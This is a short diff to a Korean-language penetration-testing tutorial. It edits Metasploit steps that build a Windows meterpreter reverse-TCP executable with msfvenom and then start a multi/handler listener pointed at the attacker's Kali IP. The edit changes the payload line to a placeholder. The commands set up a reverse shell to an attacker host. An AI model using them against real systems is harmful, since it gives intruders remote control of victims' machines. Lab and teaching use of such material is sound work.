@@ -95,7 +95,7 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f e
 ```bash
 msfconsole -q
 use exploit/multi/handler   # Metasploit에서 리버스 셸 연결을 받아 줄 모듈
-set payload windows/x64/meterpreter_reverse_tcp
+set payload <생성한 핸들러의 페이로드>    # ex) windows/shell_reverse_tcp
 set LHOST <칼리IP>
 set LPORT 4444
 exploit -j    # 백그라운드 실행
